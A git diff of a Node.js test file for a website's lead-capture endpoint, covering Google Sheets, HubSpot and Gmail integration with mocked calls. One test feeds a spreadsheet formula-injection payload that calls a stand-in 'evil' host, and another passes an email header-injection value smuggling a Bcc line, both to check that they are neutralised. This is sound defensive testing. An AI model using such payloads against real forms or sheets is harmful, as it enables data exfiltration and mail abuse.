@@ -1,7 +1,10 @@
 import assert from "node:assert/strict";
 import http from "node:http";
 import test from "node:test";
-import { _setPaceDeps, createServer, isGone, maskPhone } from "./server.mjs";
+import crypto from "node:crypto";
+import { _paceIdle, _setPaceDeps, createServer, isGone, maskPhone, PACE_SHEET_COLUMNS } from "./server.mjs";
+import { _clearGoogleTokenCache, lastCellOf, serviceAccountJwt, sheetSafe } from "./lib/pace-google.mjs";
+import { buildMime, PACE_CALL_END, renderPaceEmail } from "./lib/pace-email.mjs";
 
 function gone(path) {
   return isGone(new URL(path, "https://realquickfunds.com"));
@@ -116,7 +119,15 @@ test("HTTP: 410 spam, 200 real pages, 404 unknown, sitemap preserved", async () 
 
     assert.doesNotMatch(pace.body + thanks.body, /PACE_|TODO-LILA|—/);
     assert.match(thanks.body, /https:\/\/meet\.google\.com\/utv-sqhb-rbj/);
-    assert.match(thanks.body, /https:\/\/meetings-na2\.hubspot\.com\/justin-pilakka/);
+    assert.match(thanks.body, /href="https:\/\/meetings-na2\.hubspot\.com\/justin-pilakka"[^>]*>Book a call with Justin</);
+    assert.match(thanks.body, /href="https:\/\/meetings-na2\.hubspot\.com\/admin3005"[^>]*>Book a call with Paul</);
+    assert.match(thanks.body, /id="dealcall" hidden/);
+    assert.match(thanks.body, /id="booksmall"/);
+    assert.match(pace.body, /name="referrer"/);
+
+    for (const p of ["/server.mjs", "/server.test.mjs", "/package.json", "/lib/pace-google.mjs", "/lib/pace-email.mjs"]) {
+      assert.equal((await get(p)).status, 404, p);
+    }
 
     const pdf = await get("/pace/transactional-funding-playbook.pdf");
     assert.equal(pdf.status, 200);
@@ -181,21 +192,76 @@ function post(port, path, body, { json = true, headers = {} } = {}) {
   });
 }
 
-function paceHarness({ token = "test-token", respond } = {}) {
+const { privateKey: TEST_KEY, publicKey: TEST_PUB } = crypto.generateKeyPairSync("rsa", { modulusLength: 2048 });
+const TEST_SA = {
+  type: "service_account",
+  client_email: "pace-writer@test-project.iam.gserviceaccount.com",
+  private_key_id: "kid123",
+  private_key: TEST_KEY.export({ type: "pkcs8", format: "pem" }),
+};
+const SHEET_ENV = { PACE_SHEET_ID: "sheet-abc", GOOGLE_SA_JSON: JSON.stringify(TEST_SA) };
+const GMAIL_ENV = { GMAIL_CLIENT_ID: "cid", GMAIL_CLIENT_SECRET: "csecret", GMAIL_REFRESH_TOKEN: "rtok" };
+
+/**
+ * Mocks every outside call. `routes` maps a kind (token, append, update,
+ * hubspot, gmail) to a function (call, nthOfKind) returning { status, json }
+ * or an Error to throw.
+ */
+function paceHarness({ env = { ...SHEET_ENV }, routes = {} } = {}) {
+  _clearGoogleTokenCache();
   const calls = [];
   const logs = [];
+  const sleeps = [];
+  const kindOf = (url, method) => {
+    if (url.startsWith("https://oauth2.googleapis.com/token")) return "token";
+    if (url.includes("sheets.googleapis.com") && url.includes(":append")) return "append";
+    if (url.includes("sheets.googleapis.com") && method === "PUT") return "update";
+    if (url.startsWith("https://api.hubapi.com/")) return "hubspot";
+    if (url.startsWith("https://gmail.googleapis.com/")) return "gmail";
+    return "other";
+  };
+  const defaults = {
+    token: () => ({ status: 200, json: { access_token: "ya29.test", expires_in: 3599 } }),
+    append: () => ({ status: 200, json: { updates: { updatedRange: "'RQF Leads'!A2:P2" } } }),
+    update: () => ({ status: 200, json: {} }),
+    hubspot: () => ({ status: 201, json: {} }),
+    gmail: () => ({ status: 200, json: { id: "m1" } }),
+  };
   _setPaceDeps({
-    env: token ? { HUBSPOT_PACE_TOKEN: token } : {},
+    env,
     log: (line) => logs.push(line),
     appendFile: async () => {},
+    sleep: async (ms) => sleeps.push(ms),
     fetch: async (url, init) => {
-      calls.push({ url, init, body: JSON.parse(init.body) });
-      const r = respond ? respond(url, init, calls.length) : { status: 201 };
+      const kind = kindOf(url, init.method);
+      let body = init.body;
+      try {
+        body = JSON.parse(init.body);
+      } catch {}
+      const call = { kind, url, init, body };
+      calls.push(call);
+      const n = calls.filter((c) => c.kind === kind).length;
+      const r = (routes[kind] || defaults[kind] || (() => ({ status: 404 })))(call, n);
       if (r instanceof Error) throw r;
-      return { status: r.status, ok: r.status >= 200 && r.status < 300 };
+      return { status: r.status, ok: r.status >= 200 && r.status < 300, json: async () => r.json || {} };
     },
   });
-  return { calls, logs };
+  const of = (kind) => calls.filter((c) => c.kind === kind);
+  const summary = () => logs.find((l) => l.startsWith("pace: lead "));
+  const fallback = () => {
+    const line = logs.find((l) => l.startsWith("PACE_LEAD "));
+    return line && JSON.parse(line.slice("PACE_LEAD ".length));
+  };
+  return { calls, logs, sleeps, of, summary, fallback };
+}
+
+async function submit(body, opts) {
+  let r;
+  await withServer(async (port) => {
+    r = await post(port, "/api/pace", body, opts);
+    await _paceIdle();
+  });
+  return r;
 }
 
 const VALID = {
@@ -206,23 +272,163 @@ const VALID = {
   track: "borrower",
   deal_call: "on",
   page_url: "https://realquickfunds.com/pace/?utm_source=pace",
+  referrer: "https://www.skool.com/",
   utm_source: "pace",
   utm_campaign: "morby-call",
   company_website: "",
 };
 
-test("/api/pace: valid lead creates HubSpot contact and never logs the full phone", async () => {
-  const { calls, logs } = paceHarness();
-  await withServer(async (port) => {
-    const r = await post(port, "/api/pace", VALID);
-    assert.equal(r.status, 200);
-    assert.deepEqual(r.json, { ok: true, redirect: "/pace/thanks/?track=borrower&deal=1" });
+test("/api/pace: Sheet success appends one RAW row in column order; no HubSpot without token", async () => {
+  const h = paceHarness();
+  const r = await submit(VALID);
+  assert.equal(r.status, 200);
+  assert.deepEqual(r.json, { ok: true, redirect: "/pace/thanks/?track=borrower&deal=1" });
+
+  // Service account token: signed JWT, verifiable with the public key.
+  const [tok] = h.of("token");
+  const params = new URLSearchParams(tok.init.body);
+  assert.equal(params.get("grant_type"), "urn:ietf:params:oauth:grant-type:jwt-bearer");
+  const [hdr, claims, sig] = params.get("assertion").split(".");
+  assert.deepEqual(JSON.parse(Buffer.from(hdr, "base64url")), { alg: "RS256", typ: "JWT", kid: "kid123" });
+  const c = JSON.parse(Buffer.from(claims, "base64url"));
+  assert.equal(c.iss, TEST_SA.client_email);
+  assert.equal(c.scope, "https://www.googleapis.com/auth/spreadsheets");
+  assert.equal(c.aud, "https://oauth2.googleapis.com/token");
+  assert.equal(c.exp - c.iat, 3600);
+  assert.ok(crypto.verify("RSA-SHA256", Buffer.from(`${hdr}.${claims}`), TEST_PUB, Buffer.from(sig, "base64url")));
+
+  const [app] = h.of("append");
+  assert.equal(
+    app.url,
+    "https://sheets.googleapis.com/v4/spreadsheets/sheet-abc/values/A%3AP:append?valueInputOption=RAW&insertDataOption=INSERT_ROWS&includeValuesInResponse=false",
+  );
+  assert.equal(app.init.method, "POST");
+  assert.equal(app.init.headers.authorization, "Bearer ya29.test");
+  const row = app.body.values[0];
+  assert.equal(row.length, PACE_SHEET_COLUMNS.length);
+  const byCol = Object.fromEntries(PACE_SHEET_COLUMNS.map((k, i) => [k, row[i]]));
+  assert.match(byCol.timestamp_mt, /^\d{4}-\d{2}-\d{2} \d{2}:\d{2}:\d{2}$/);
+  assert.deepEqual({ ...byCol, timestamp_mt: "" }, {
+    timestamp_mt: "",
+    first_name: "Jane",
+    last_name: "Q Investor",
+    email: "jane@example.com",
+    phone: "(801) 555-0199",
+    track: "borrower",
+    deal_call_requested: "yes",
+    utm_source: "pace",
+    utm_medium: "",
+    utm_campaign: "morby-call",
+    utm_content: "",
+    utm_term: "",
+    referrer: "https://www.skool.com/",
+    page_url: VALID.page_url,
+    lead_source: "pace-burner-2026-12-01",
+    hubspot_synced: "no",
   });
-  assert.equal(calls.length, 1);
-  assert.equal(calls[0].url, "https://api.hubapi.com/crm/v3/objects/contacts");
-  assert.equal(calls[0].init.method, "POST");
-  assert.equal(calls[0].init.headers.authorization, "Bearer test-token");
-  assert.deepEqual(calls[0].body.properties, {
+
+  assert.equal(h.of("hubspot").length, 0);
+  assert.equal(h.of("update").length, 0);
+  assert.equal(h.of("gmail").length, 0);
+  assert.equal(h.fallback(), undefined);
+  assert.equal(h.summary(), "pace: lead sheet=ok hubspot=skipped email_sent=off track=borrower deal_call=true phone=***99");
+  assert.ok(h.logs.every((l) => !l.includes("555-0199")));
+  assert.equal(maskPhone(VALID.phone), "***99");
+});
+
+test("/api/pace: access token is cached across submissions", async () => {
+  const h = paceHarness();
+  await withServer(async (port) => {
+    await post(port, "/api/pace", VALID);
+    await post(port, "/api/pace", { ...VALID, email: "b@example.com" });
+    await _paceIdle();
+  });
+  assert.equal(h.of("token").length, 1);
+  assert.equal(h.of("append").length, 2);
+});
+
+test("/api/pace: Sheet failure falls back to a PACE_LEAD line and still shows thank-you", async () => {
+  const h = paceHarness({ routes: { append: () => ({ status: 403 }) } });
+  const r = await submit(VALID);
+  assert.equal(r.status, 200);
+  assert.equal(r.json.ok, true);
+  assert.equal(h.of("append").length, 1, "403 is not retried");
+  const lead = h.fallback();
+  assert.ok(lead, "expected a PACE_LEAD fallback line");
+  assert.equal(lead.reason, "sheet status 403");
+  assert.equal(lead.email, "jane@example.com");
+  assert.equal(lead.phone, "(801) 555-0199");
+  assert.equal(lead.lead_track, "borrower");
+  assert.equal(lead.deal_call_requested, true);
+  assert.equal(lead.hubspot_synced, "no");
+  assert.equal(lead.referrer, "https://www.skool.com/");
+  assert.deepEqual(lead.utm, { utm_source: "pace", utm_campaign: "morby-call" });
+  assert.match(h.summary(), /^pace: lead sheet=fail hubspot=skipped email_sent=off .* sheet_reason="sheet status 403"$/);
+});
+
+test("/api/pace: Sheet 429/5xx is retried once; success on retry means no fallback", async () => {
+  let h = paceHarness({ routes: { append: (c, n) => (n === 1 ? { status: 503 } : { status: 200, json: {} }) } });
+  assert.equal((await submit(VALID)).json.ok, true);
+  assert.equal(h.of("append").length, 2);
+  assert.deepEqual(h.sleeps, [400]);
+  assert.equal(h.fallback(), undefined);
+
+  h = paceHarness({ routes: { append: () => ({ status: 429 }) } });
+  assert.equal((await submit(VALID)).json.ok, true);
+  assert.equal(h.of("append").length, 2, "only one retry");
+  assert.equal(h.fallback().reason, "sheet status 429");
+
+  h = paceHarness({ routes: { append: () => new TypeError("fetch failed") } });
+  assert.equal((await submit(VALID)).json.ok, true);
+  assert.equal(h.of("append").length, 2);
+  assert.equal(h.fallback().reason, "fetch failed");
+});
+
+test("/api/pace: formula injection is escaped with a leading apostrophe", async () => {
+  assert.equal(sheetSafe("=HYPERLINK(\"http://x\")"), "'=HYPERLINK(\"http://x\")");
+  assert.equal(sheetSafe("+1 801 555 0199"), "'+1 801 555 0199");
+  assert.equal(sheetSafe("-2+3"), "'-2+3");
+  assert.equal(sheetSafe("@SUM(A1)"), "'@SUM(A1)");
+  assert.equal(sheetSafe("Jane"), "Jane");
+  assert.equal(sheetSafe("a=b"), "a=b");
+  assert.equal(sheetSafe(""), "");
+
+  const h = paceHarness();
+  await submit({ ...VALID, firstname: "=IMPORTXML(\"http://evil\",\"//a\")", lastname: "@Smith", phone: "+1 801 555 0199", utm_source: "-cmd" });
+  const row = h.of("append")[0].body.values[0];
+  assert.equal(row[1], "'=IMPORTXML(\"http://evil\",\"//a\")");
+  assert.equal(row[2], "'@Smith");
+  assert.equal(row[4], "'+1 801 555 0199");
+  assert.equal(row[7], "'-cmd");
+});
+
+test("/api/pace: missing Sheet env or bad service account JSON falls back without calling Google", async () => {
+  for (const [env, reason] of [
+    [{}, "no-sheet-config"],
+    [{ PACE_SHEET_ID: "sheet-abc" }, "no-sheet-config"],
+    [{ GOOGLE_SA_JSON: SHEET_ENV.GOOGLE_SA_JSON }, "no-sheet-config"],
+    [{ PACE_SHEET_ID: "sheet-abc", GOOGLE_SA_JSON: "{not json" }, "bad-sa-json"],
+    [{ PACE_SHEET_ID: "sheet-abc", GOOGLE_SA_JSON: "{}" }, "bad-sa-json"],
+  ]) {
+    const h = paceHarness({ env });
+    const r = await submit(VALID);
+    assert.equal(r.json.ok, true);
+    assert.equal(h.calls.length, 0);
+    assert.equal(h.fallback().reason, reason);
+    assert.ok(h.logs.every((l) => !l.includes("BEGIN PRIVATE KEY")), "never logs the key");
+  }
+});
+
+test("/api/pace: with HubSpot token, Sheet first then HubSpot, then hubspot_synced=yes written back", async () => {
+  const h = paceHarness({ env: { ...SHEET_ENV, HUBSPOT_PACE_TOKEN: "test-token" } });
+  const r = await submit(VALID);
+  assert.equal(r.json.ok, true);
+  assert.deepEqual(h.calls.map((c) => c.kind), ["token", "append", "hubspot", "update"]);
+  assert.equal(h.of("append")[0].body.values[0][15], "pending");
+  const [hs] = h.of("hubspot");
+  assert.equal(hs.url, "https://api.hubapi.com/crm/v3/objects/contacts");
+  assert.equal(hs.init.headers.authorization, "Bearer test-token");
+  assert.deepEqual(hs.body.properties, {
     firstname: "Jane",
     lastname: "Q Investor",
     email: "jane@example.com",
@@ -230,29 +436,47 @@ test("/api/pace: valid lead creates HubSpot contact and never logs the full phon
     lead_source_detail: "pace-burner-2026-12-01",
     lead_track: "borrower",
     deal_call_requested: "true",
-    playbook_requested_at: calls[0].body.properties.playbook_requested_at,
+    playbook_requested_at: hs.body.properties.playbook_requested_at,
   });
-  assert.match(calls[0].body.properties.playbook_requested_at, /^\d{4}-\d{2}-\d{2}$/);
-  assert.ok(logs.every((l) => !l.includes("555-0199") && !l.startsWith("PACE_LEAD")));
-  assert.equal(maskPhone(VALID.phone), "***99");
+  const [up] = h.of("update");
+  assert.equal(up.init.method, "PUT");
+  assert.match(up.url, /values\/'RQF%20Leads'!P2\?valueInputOption=RAW$/);
+  assert.deepEqual(up.body.values, [["yes"]]);
+  assert.equal(h.fallback(), undefined);
+  assert.match(h.summary(), /sheet=ok hubspot=yes email_sent=off/);
 });
 
-test("/api/pace: existing contact (409) is updated by email", async () => {
-  const { calls } = paceHarness({ respond: (url, init, n) => ({ status: n === 1 ? 409 : 200 }) });
-  await withServer(async (port) => {
-    const r = await post(port, "/api/pace", { ...VALID, track: "funder", deal_call: "" });
-    assert.equal(r.status, 200);
-    assert.equal(r.json.redirect, "/pace/thanks/?track=funder");
+test("/api/pace: HubSpot 409 updates by email; HubSpot failure writes hubspot_synced=no, no fallback", async () => {
+  let h = paceHarness({
+    env: { ...SHEET_ENV, HUBSPOT_PACE_TOKEN: "t" },
+    routes: { hubspot: (c, n) => ({ status: n === 1 ? 409 : 200 }) },
   });
-  assert.equal(calls.length, 2);
-  assert.equal(calls[1].init.method, "PATCH");
-  assert.match(calls[1].url, /contacts\/jane%40example\.com\?idProperty=email$/);
-  assert.equal(calls[1].body.properties.lead_track, "funder");
-  assert.equal(calls[1].body.properties.deal_call_requested, "false");
+  await submit({ ...VALID, track: "funder", deal_call: "" });
+  const hs = h.of("hubspot");
+  assert.equal(hs.length, 2);
+  assert.equal(hs[1].init.method, "PATCH");
+  assert.match(hs[1].url, /contacts\/jane%40example\.com\?idProperty=email$/);
+  assert.equal(hs[1].body.properties.deal_call_requested, "false");
+  assert.deepEqual(h.of("update")[0].body.values, [["yes"]]);
+
+  h = paceHarness({ env: { ...SHEET_ENV, HUBSPOT_PACE_TOKEN: "t" }, routes: { hubspot: () => ({ status: 500 }) } });
+  assert.equal((await submit(VALID)).json.ok, true);
+  assert.deepEqual(h.of("update")[0].body.values, [["no"]]);
+  assert.equal(h.fallback(), undefined, "Sheet has the lead, so no PACE_LEAD line");
+  assert.match(h.summary(), /hubspot=no .*hubspot_reason="hubspot status 500"/);
+
+  // Sheet and HubSpot both down: fallback line records hubspot_synced=no.
+  h = paceHarness({
+    env: { ...SHEET_ENV, HUBSPOT_PACE_TOKEN: "t" },
+    routes: { append: () => ({ status: 500 }), hubspot: () => new TypeError("fetch failed") },
+  });
+  assert.equal((await submit(VALID)).json.ok, true);
+  assert.equal(h.fallback().hubspot_synced, "no");
+  assert.equal(h.of("update").length, 0);
 });
 
 test("/api/pace: missing email is rejected", async () => {
-  const { calls } = paceHarness();
+  const h = paceHarness();
   await withServer(async (port) => {
     const r = await post(port, "/api/pace", { ...VALID, email: "" });
     assert.equal(r.status, 400);
@@ -262,11 +486,11 @@ test("/api/pace: missing email is rejected", async () => {
     assert.equal(bad.status, 400);
     assert.equal(bad.json.field, "email");
   });
-  assert.equal(calls.length, 0);
+  assert.equal(h.calls.length, 0);
 });
 
 test("/api/pace: first and last name are required; a single name field still works", async () => {
-  const { calls } = paceHarness();
+  const h = paceHarness();
   await withServer(async (port) => {
     const noFirst = await post(port, "/api/pace", { ...VALID, firstname: "" });
     assert.equal(noFirst.status, 400);
@@ -274,17 +498,22 @@ test("/api/pace: first and last name are required; a single name field still wor
     const noLast = await post(port, "/api/pace", { ...VALID, lastname: " " });
     assert.equal(noLast.status, 400);
     assert.equal(noLast.json.field, "lastname");
+    const bad = await post(port, "/api/pace", { ...VALID, phone: "12" });
+    assert.equal(bad.status, 400);
+    assert.equal(bad.json.field, "phone");
     const { firstname, lastname, ...rest } = VALID;
     const single = await post(port, "/api/pace", { ...rest, name: "Sam Lee" });
     assert.equal(single.status, 200);
+    await _paceIdle();
   });
-  assert.equal(calls.length, 1);
-  assert.equal(calls[0].body.properties.firstname, "Sam");
-  assert.equal(calls[0].body.properties.lastname, "Lee");
+  const rows = h.of("append");
+  assert.equal(rows.length, 1);
+  assert.equal(rows[0].body.values[0][1], "Sam");
+  assert.equal(rows[0].body.values[0][2], "Lee");
 });
 
 test("/api/pace: missing or invalid track is rejected", async () => {
-  const { calls } = paceHarness();
+  const h = paceHarness();
   await withServer(async (port) => {
     const { track, ...noTrack } = VALID;
     const r = await post(port, "/api/pace", noTrack);
@@ -294,53 +523,95 @@ test("/api/pace: missing or invalid track is rejected", async () => {
     assert.equal(bad.status, 400);
     assert.equal(bad.json.field, "track");
   });
-  assert.equal(calls.length, 0);
-});
-
-test("/api/pace: honeypot submissions get a fake success and are not sent", async () => {
-  const { calls, logs } = paceHarness();
-  await withServer(async (port) => {
-    const r = await post(port, "/api/pace", { ...VALID, company_website: "http://spam.example" });
-    assert.equal(r.status, 200);
-    assert.equal(r.json.ok, true);
-  });
-  assert.equal(calls.length, 0);
-  assert.equal(logs.length, 0);
-});
-
-test("/api/pace: HubSpot failure falls back to a PACE_LEAD line and still succeeds", async () => {
-  const { calls, logs } = paceHarness({ respond: () => ({ status: 500 }) });
-  await withServer(async (port) => {
-    const r = await post(port, "/api/pace", VALID);
-    assert.equal(r.status, 200);
-    assert.equal(r.json.ok, true);
-  });
-  assert.equal(calls.length, 1);
-  const line = logs.find((l) => l.startsWith("PACE_LEAD "));
-  assert.ok(line, "expected a PACE_LEAD fallback line");
-  const lead = JSON.parse(line.slice("PACE_LEAD ".length));
-  assert.equal(lead.email, "jane@example.com");
-  assert.equal(lead.phone, "(801) 555-0199");
-  assert.equal(lead.lead_track, "borrower");
-  assert.equal(lead.deal_call_requested, true);
-  assert.equal(lead.reason, "hubspot status 500");
-  assert.deepEqual(lead.utm, { utm_source: "pace", utm_campaign: "morby-call" });
-  assert.equal(lead.page_url, VALID.page_url);
-});
-
-test("/api/pace: network error and missing token both fall back", async () => {
-  let h = paceHarness({ respond: () => new TypeError("fetch failed") });
-  await withServer(async (port) => {
-    assert.equal((await post(port, "/api/pace", VALID)).json.ok, true);
-  });
-  assert.ok(h.logs.some((l) => l.startsWith("PACE_LEAD ") && l.includes('"reason":"fetch failed"')));
-
-  h = paceHarness({ token: "" });
-  await withServer(async (port) => {
-    assert.equal((await post(port, "/api/pace", VALID)).json.ok, true);
-  });
   assert.equal(h.calls.length, 0);
-  assert.ok(h.logs.some((l) => l.startsWith("PACE_LEAD ") && l.includes('"reason":"no-token"')));
+});
+
+test("/api/pace: honeypot submissions get a fake success and nothing is written or sent", async () => {
+  const h = paceHarness({ env: { ...SHEET_ENV, HUBSPOT_PACE_TOKEN: "t", PACE_EMAIL_ENABLED: "true", ...GMAIL_ENV } });
+  const r = await submit({ ...VALID, company_website: "http://spam.example" });
+  assert.equal(r.status, 200);
+  assert.equal(r.json.ok, true);
+  assert.equal(h.calls.length, 0);
+  assert.equal(h.logs.length, 0);
+});
+
+test("/api/pace: email is off unless PACE_EMAIL_ENABLED is exactly true", async () => {
+  for (const flag of [undefined, "", "TRUE", "1", "yes", " true"]) {
+    const env = { ...SHEET_ENV, ...GMAIL_ENV };
+    if (flag !== undefined) env.PACE_EMAIL_ENABLED = flag;
+    const h = paceHarness({ env });
+    await submit(VALID);
+    assert.equal(h.of("gmail").length, 0, `flag ${JSON.stringify(flag)}`);
+    assert.match(h.summary(), /email_sent=off/);
+  }
+});
+
+test("/api/pace: email enabled sends one Gmail message from Paul; failures never break the form", async () => {
+  let h = paceHarness({ env: { ...SHEET_ENV, ...GMAIL_ENV, PACE_EMAIL_ENABLED: "true" } });
+  assert.equal((await submit(VALID)).json.ok, true);
+  const tokens = h.of("token");
+  assert.equal(tokens.length, 2, "one service account token, one Gmail token");
+  const rt = new URLSearchParams(tokens[1].init.body);
+  assert.equal(rt.get("grant_type"), "refresh_token");
+  assert.equal(rt.get("refresh_token"), "rtok");
+  const [g] = h.of("gmail");
+  assert.equal(g.url, "https://gmail.googleapis.com/gmail/v1/users/me/messages/send");
+  const mime = Buffer.from(g.body.raw, "base64url").toString("utf8");
+  assert.match(mime, /^From: Paul Brown <paul@realquickfunds\.com>\r\nTo: jane@example\.com\r\nSubject: Your Transactional Funding Playbook is here\r\n/);
+  assert.match(mime, /multipart\/alternative/);
+  assert.match(h.summary(), /sheet=ok hubspot=skipped email_sent=yes/);
+
+  // Gmail down: still ok, Sheet row written, logged as email_sent=no.
+  h = paceHarness({ env: { ...SHEET_ENV, ...GMAIL_ENV, PACE_EMAIL_ENABLED: "true" }, routes: { gmail: () => ({ status: 500 }) } });
+  assert.equal((await submit(VALID)).json.ok, true);
+  assert.equal(h.of("append").length, 1);
+  assert.match(h.summary(), /email_sent=no .*email_reason="gmail status 500"/);
+
+  // Enabled but no Gmail credentials.
+  h = paceHarness({ env: { ...SHEET_ENV, PACE_EMAIL_ENABLED: "true" } });
+  assert.equal((await submit(VALID)).json.ok, true);
+  assert.equal(h.of("gmail").length, 0);
+  assert.match(h.summary(), /email_sent=no .*email_reason="no-gmail-config"/);
+
+  // Gmail token refused: also just email_sent=no.
+  h = paceHarness({
+    env: { ...SHEET_ENV, ...GMAIL_ENV, PACE_EMAIL_ENABLED: "true" },
+    routes: { token: (c, n) => (n === 1 ? { status: 200, json: { access_token: "a", expires_in: 3600 } } : { status: 400 }) },
+  });
+  assert.equal((await submit(VALID)).json.ok, true);
+  assert.match(h.summary(), /email_sent=no .*email_reason="google token status 400"/);
+});
+
+test("pace email: both tracks render the right copy, links, no em-dashes, no phone number", () => {
+  const before = PACE_CALL_END - 60 * 60 * 1000;
+  const b = renderPaceEmail({ firstname: "Jane", lead_track: "borrower", deal_call_requested: false }, before);
+  assert.equal(b.subject, "Your Transactional Funding Playbook is here");
+  assert.match(b.text, /^Hi Jane,\n\nHere's your copy of the Transactional Funding Playbook: https:\/\/realquickfunds\.com\/pace\/transactional-funding-playbook\.pdf/);
+  assert.match(b.text, /Join here: https:\/\/meet\.google\.com\/utv-sqhb-rbj/);
+  assert.match(b.text, /Most deals don't die from bad numbers/);
+  assert.doesNotMatch(b.text, /P\.S\./);
+  assert.match(b.html, /<a href="https:\/\/meet\.google\.com\/utv-sqhb-rbj"/);
+
+  const f = renderPaceEmail({ firstname: "<b>Al</b>", lead_track: "funder", deal_call_requested: true }, before);
+  assert.match(f.text, /\$83K in referral fees/);
+  assert.match(f.text, /P\.S\. .*admin3005 or with Justin: https:\/\/meetings-na2\.hubspot\.com\/justin-pilakka/);
+  assert.match(f.html, /Hi &lt;b&gt;Al&lt;\/b&gt;,/);
+  assert.doesNotMatch(f.text, /\[[A-Z ]+\]/, "no unfilled placeholders");
+
+  for (const m of [b, f]) {
+    assert.doesNotMatch(m.text + m.html + m.subject, /—|–/);
+    assert.doesNotMatch(m.text + m.html, /801-598-7171|partner lender/i);
+  }
+
+  const after = renderPaceEmail({ firstname: "Jane", lead_track: "funder" }, PACE_CALL_END + 1);
+  assert.doesNotMatch(after.text, /tonight|meet\.google/);
+  assert.match(after.text, /\n\nEvery week we get on calls in the Funding Hub/);
+  assert.equal(after.preview, "");
+
+  assert.throws(() => buildMime({ to: "a@b.com\r\nBcc: x@y.com", subject: "s", text: "t", html: "h" }), /bad-recipient/);
+  assert.equal(lastCellOf("'RQF Leads'!A7:P7"), "'RQF Leads'!P7");
+  assert.equal(lastCellOf("Sheet1!A7"), "Sheet1!A7");
+  assert.equal(serviceAccountJwt(TEST_SA, "s", 1000).split(".").length, 3);
 });
 
 test("/api/pace: no-JS form post redirects; GET is 405; rate limit returns 429", async () => {
@@ -361,6 +632,7 @@ test("/api/pace: no-JS form post redirects; GET is 405; rate limit returns 429",
       }),
     );
     assert.equal(get, 405);
+    await _paceIdle();
   });
 
   paceHarness();
@@ -371,5 +643,6 @@ test("/api/pace: no-JS form post redirects; GET is 405; rate limit returns 429",
     assert.deepEqual(statuses, [200, 200, 200, 200, 200, 200, 200, 200, 429]);
     const other = await post(port, "/api/pace", VALID, { headers: { "x-forwarded-for": "198.51.100.4" } });
     assert.equal(other.status, 200);
+    await _paceIdle();
   });
 });
